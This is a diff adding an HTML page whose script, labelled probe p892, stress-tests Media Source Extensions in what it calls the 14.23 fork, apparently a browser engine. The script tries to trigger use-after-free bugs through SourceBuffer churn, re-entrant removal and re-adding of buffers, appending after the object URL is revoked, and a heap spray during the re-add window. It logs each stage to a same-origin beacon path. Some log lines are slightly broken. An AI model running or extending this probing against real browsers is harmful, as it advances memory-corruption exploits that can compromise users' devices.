@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p892 — MSE/SourceBuffer binding-lifetime stress (the LAST unexplored
+// JS-reachable subsystem of the 14.23 fork, revealed by p891).
+//
+// Fixture shapes (binding-UAF class, same law that closed the other families):
+//   S1: MediaSource instance + createObjectURL(video) — live attach
+//   S2: SourceBuffer churn — addSourceBuffer + appendBuffer + revoke cycles
+//   S3: sourceopen handler re-entrancy (the trigger shape of historic
+//       CVE-2023-class MSE UAFs: JS inside sourceopen free-running
+//       while sourcebuffers list mutates)
+//   S4: removeSourceBuffer + GC pressure interleave
+//   S5: detach — objectURL revoke while MediaSource still open, then
+//       append into the detached-buffer lane
+// Staged beacons (p888 law): each stage beacons BEFORE its risky step.
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){
+  say('['+tag+'] '+d);
+  try{ fetch('/beacon/p892-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(), {keepalive:true}); }catch(e){}
+  try{ new Image().src='/beacon/p892i-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){}
+}
+
+function main(){
+  bk('S1', 'MediaSource instance + objectURL(video) attach');
+  var ms = null, url = null, video = null, sb = null;
+  try{
+    ms = new MediaSource();
+    url = URL.createObjectURL(ms);
+    video = document.createElement('video');
+    video.src = url;
+    document.body.appendChild(video);
+    bk('S1R1', 'instantiated: url=' + String(url).slice(0, 30) + ' readyState=' + ms.readyState);
+  }catch(e){ bk('S1-ERR', String(e).slice(0,60)); }
+
+  // ---- S2: sourceopen + SourceBuffer churn ----
+  bk('S2', 'sourceopen attach + SourceBuffer add/append/cycle xN');
+  try{
+    ms.addEventListener('sourceopen', function(){
+      try{
+        bk('S2E', 'sourceopen fired, readyState=' + ms.readyState);
+        var sbLocal = ms.addSourceBuffer('video/mp4; codecs="avc1.64001f"');
+        sb = sbLocal;
+        bk('S2R1', 'addSourceBuffer OK: up=' + sbLocal.updateend + ' ts=' + typeof sbLocal.timestampOffset);
+
+        // appendBuffer churn: small init-segment-ish bytes, then abort
+        var bufChunk = new ArrayBuffer(4096);
+        new Uint8Array(bufChunk)[4] = 0x08;
+        var appended = 0, errs = 0;
+        sb.addEventListener('updateend', function(){ appended++; });
+        for (var i = 0; i < 120; i++){
+          try{
+            sb.appendBuffer(bufChunk);
+            if (sb.updating) sb.abort();
+          }catch(e){ errs++; }
+        }
+        bk('S2R2', '120 append/abort cycles: appended-events=' + appended + ' errs=' + errs);
+
+        // ---- S3: re-entrant mutator inside sourceopen cascade ----
+        bk('S3', 'removeSourceBuffer + re-add inside updateend cascade');
+        try{
+          var removed = 0;
+          sb.addEventListener('error', function(){ removed++; });
+          try{ ms.removeSourceBuffer(sbLocal); removed++; }catch(e){}
+          var sb2 = ms.addSourceBuffer('audio/mp4; codecs="mp4a.40.2"');
+          bk('S3R', 'remove+readd OK removed=' + removed + ' buffersNow=');
+          // spray during the re-add window
+          for (var s = 0; s < 64; s++){
+            var ab = new ArrayBuffer(768);
+            new Uint32Array(ab)[0] = 0x4D534546 + s;
+          }
+          bk('S3R2', '64x 768B spray done across re-add window');
+        }catch(e3){ bk('S3-ERR', String(e3).slice(0,60)); }
+
+        // ---- S4: detach / revoke-while-open (use-after-detach lane) ----
+        bk('S4', 'revoke objectURL while sourceopen + late append');
+        try{
+          URL.revokeObjectURL(url);
+          // late append into a possibly-detached buffer
+          setTimeout(function(){
+            try{
+              sb.appendBuffer(new ArrayBuffer(1024));
+              bk('S4R', 'append-after-revoke survived');
+            }catch(e4){ bk('S4R-ERR', 'append-after-revoke threw: ' + String(e4).slice(0,50)); }
+            bk('DONE', 'MSE stress complete');
+          }, 150);
+        }catch(e4){ bk('S4-ERR', String(e4).slice(0,60)); }
+      }catch(e2){ bk('S2-ERR', String(e2).slice(0,60)); }
+    });
+  }catch(e){ bk('S2-ERR', String(e).slice(0,60)); }
+
+  // hard deadline in case sourceopen never fires (codec unsupported)
+  setTimeout(function(){
+    if (ms && ms.readyState === 'closed'){
+      bk('DEADLINE', 'sourceopen never fired (readyState=closed) — codec gate, stress skipped mid-lane');
+      bk('DONE', 'MSE stress ended at deadline');
+    }
+  }, 3000);
+}
+main();
+</script>
+</body>
+</html>
